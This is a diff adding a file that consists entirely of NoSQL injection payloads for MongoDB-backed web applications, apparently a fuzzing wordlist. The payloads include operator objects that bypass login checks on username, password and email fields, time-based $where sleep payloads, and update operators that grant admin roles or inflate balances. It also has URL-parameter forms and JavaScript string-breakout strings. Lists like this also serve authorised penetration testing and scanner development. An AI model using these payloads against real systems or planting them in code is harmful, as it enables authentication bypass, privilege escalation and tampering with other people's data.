@@ -1,0 +1,114 @@
+{"$ne":null}
+{"$ne":""}
+{"$ne":1}
+{"$ne":-1}
+{"$gt":""}
+{"$gte":""}
+{"$lt":"~"}
+{"$lte":"~"}
+{"$gt":-1}
+{"$gte":0}
+{"$in":[""]}
+{"$nin":[""]}
+{"$exists":true}
+{"$exists":false}
+{"$regex":".*"}
+{"$regex":"^a"}
+{"$regex":"^.{1}$"}
+{"$regex":"^.*$","$options":"i"}
+{"$not":{"$eq":""}}
+{"$not":/a/}
+{"$type":2}
+{"$type":"string"}
+{"$mod":[1,0]}
+{"$all":[]}
+{"$size":0}
+{"$elemMatch":{"$ne":null}}
+{"$expr":{"$eq":[1,1]}}
+{"$where":"1==1"}
+{"$where":"return true"}
+{"$where":"function(){return true}"}
+{"$where":"this.password.length>0"}
+{"$where":"this.password.match(/.*/)"}
+{"$where":"sleep(5000)"}
+{"$where":"sleep(5000)||true"}
+{"$where":"function(){sleep(5000);return true}"}
+{"$where":"var d=new Date();do{var c=new Date()}while(c-d<5000);return true"}
+{"$function":{"body":"function(){return true}","args":[],"lang":"js"}}
+{"$accumulator":{"init":"function(){return true}","accumulate":"function(){return true}","accumulateArgs":[],"merge":"function(){return true}","lang":"js"}}
+{"$comment":"nosqli"}
+{"$jsonSchema":{}}
+{"username":{"$ne":null},"password":{"$ne":null}}
+{"username":{"$gt":""},"password":{"$gt":""}}
+{"username":"admin","password":{"$ne":""}}
+{"username":"admin","password":{"$gt":""}}
+{"username":"admin","password":{"$regex":".*"}}
+{"username":"admin","password":{"$regex":"^a"}}
+{"username":"admin","password":{"$ne":"wrongpassword"}}
+{"username":{"$regex":"^adm"},"password":{"$ne":""}}
+{"username":{"$in":["admin","administrator","root"]},"password":{"$ne":""}}
+{"email":{"$ne":null},"password":{"$ne":null}}
+{"email":{"$gt":""},"password":{"$gt":""}}
+{"email":"admin@example.com","password":{"$ne":""}}
+{"$or":[{},{"a":"a"}]}
+{"$or":[{"username":"admin"},{"username":{"$ne":null}}]}
+{"$and":[{"username":{"$ne":null}},{"password":{"$ne":null}}]}
+{"$nor":[{"a":"a"}]}
+{"username":{"$ne":null},"password":{"$ne":null},"$comment":"bypass"}
+{"_id":{"$ne":null}}
+{"_id":{"$oid":"000000000000000000000000"}}
+{"role":{"$ne":"user"}}
+{"isAdmin":{"$ne":false}}
+{"$set":{"isAdmin":true}}
+{"$set":{"role":"admin"}}
+{"$unset":{"password":""}}
+{"$rename":{"role":"x"}}
+{"$inc":{"balance":1000000}}
+{"$push":{"roles":"admin"}}
+{"$addToSet":{"roles":"admin"}}
+username[$ne]=null&password[$ne]=null
+username[$ne]=x&password[$ne]=x
+username[$gt]=&password[$gt]=
+username[$gte]=&password[$gte]=
+username[$regex]=.*&password[$regex]=.*
+username[$regex]=^adm&password[$ne]=
+username=admin&password[$ne]=x
+username=admin&password[$gt]=
+username=admin&password[$regex]=.*
+username=admin&password[$regex]=^a
+username=admin&password[$exists]=true
+email[$ne]=null&password[$ne]=null
+email[$gt]=&password[$gt]=
+email=admin@example.com&password[$ne]=x
+id[$ne]=1
+id[$gt]=0
+id[$exists]=true
+role[$ne]=user
+isAdmin[$ne]=false
+username[$in][]=admin&password[$ne]=x
+username[$nin][]=&password[$ne]=x
+username[$not][$eq]=&password[$ne]=x
+username[$where]=1==1
+$where=1==1
+$where=sleep(5000)
+filter[$ne]=null
+sort[$ne]=1
+limit[$ne]=1
+search[$regex]=.*
+query[$where]=return true
+' || 1==1
+' || '1'=='1
+" || "1"=="1
+' || true || '
+'||'1'=='1
+'; return true; var x='
+'; return this.password.length>0; var x='
+'; sleep(5000); var x='
+"; return true; //
+%27%20%7C%7C%20%271%27%3D%3D%271
+a' || 1==1 || 'a
+[$ne]=1
+[$ne]=null
+[$gt]=
+[$regex]=.*
+[$where]=1==1
